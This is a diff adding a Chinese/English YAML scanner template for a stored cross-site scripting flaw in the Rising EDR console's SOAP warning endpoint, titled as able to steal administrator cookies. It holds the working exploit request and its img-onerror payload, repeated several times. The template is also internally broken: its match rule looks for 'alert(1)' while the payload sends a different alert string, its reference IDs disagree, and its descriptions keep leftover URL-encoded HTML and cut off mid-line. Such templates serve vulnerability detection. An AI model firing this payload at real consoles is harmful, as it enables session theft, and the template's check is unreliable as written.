@@ -1,0 +1,126 @@
+Id:
+VulnIde: 'vuln-Tss-5297'
+Name: '瑞星EDR-XSS漏洞可打管理员cookie'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/ESM/WebService/ServerOperate.asmx'
+    Headers: |-
+      Content-Type: text/xml; charset=utf-8
+      SOAPAction: "Rising.ESM.WebUI.WebService/SendWaring"
+    PostData: |-
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+      <soap:Body>
+      <SendWaring xmlns="Rising.ESM.WebUI.WebService">
+      <waring>{"logid":1,"type":1,"caption":"aaaaa<img src=2>a","content":"aa<img src=333331 onerror=alert(/xsshack/)>a","date":"2022-07-04 11:05","state":1,"desc":"xxxxxxx"}</waring>
+      </SendWaring>
+      </soap:Body>
+      </soap:Envelope>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】瑞星EDR-XSS漏洞可打管理员cookie
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E瑞星EDR-XSS漏洞可打管理员cookie%3C/h2%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /ESM/WebService/ServerOperate.asmx HTTP/1.1
+  Host: 192.168.102.132
+  Content-Type: text/xml; charset=utf-8
+  Content-Length: 536
+  SOAPAction: "Rising.ESM.WebUI.WebService/SendWaring"
+  <?xml version="1.0" encoding="utf-8"?>
+  <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+   <soap:Body>
+   <SendWaring xmlns="Rising.ESM.WebUI.WebService">
+   <waring>{"logid":1,"type":1,"caption":"aaaaa<img src=2>a","content":"aa<img src=333331 onerror=alert(/xsshack/)>a","date":"2022-07-04 11:05","state":1,"desc":"xxxxxxx"}</waring>
+   </SendWaring>
+   </soap:Body>
+  </soap:Envelope>
+  %3C/pre%3E
+  ## 瑞星EDR-XSS漏洞可打管理员cookie
+  ## poc
+  ```
+  POST /ESM/WebService/ServerOperate.asmx HTTP/1.1
+  Host: 192.168.102.132
+  Content-Type: text/xml; charset=utf-8
+  Content-Length: 536
+  SOAPAction: "Rising.ESM.WebUI.WebService/SendWaring"
+  <?xml version="1.0" encoding="utf-8"?>
+  <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-8830）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108830
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 瑞星EDR-XSS漏洞可打管理员cookie
+    Description: |
+      【语料描述】瑞星EDR-XSS漏洞可打管理员cookie
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E瑞星EDR-XSS漏洞可打管理员cookie%3C/h2%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /ESM/WebService/ServerOperate.asmx HTTP/1.1
+      Host: 192.168.102.132
+      Content-Type: text/xml; charset=utf-8
+      Content-Length: 536
+      SOAPAction: "Rising.ESM.WebUI.WebService/SendWaring"
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+       <soap:Body>
+       <SendWaring xmlns="Rising.ESM.WebUI.WebService">
+       <waring>{"logid":1,"type":1,"caption":"aaaaa<img src=2>a","content":"aa<img src=333331 onerror=alert(/xsshack/)>a","date":"2022-07-04 11:05","state":1,"desc":"xxxxxxx"}</waring>
+       </SendWaring>
+       </soap:Body>
+      </soap:Envelope>
+      %3C/pre%3E
+      ## 瑞星EDR-XSS漏洞可打管理员cookie
+      ## poc
+      ```
+      POST /ESM/WebService/ServerOperate.asmx HTTP/1.1
+      Host: 192.168.102.132
+      Content-Type: text/xml; charset=utf-8
+      Content-Length: 536
+      SOAPAction: "Rising.ESM.WebUI.WebService/SendWaring"
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-8830）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-8830)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-8830). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
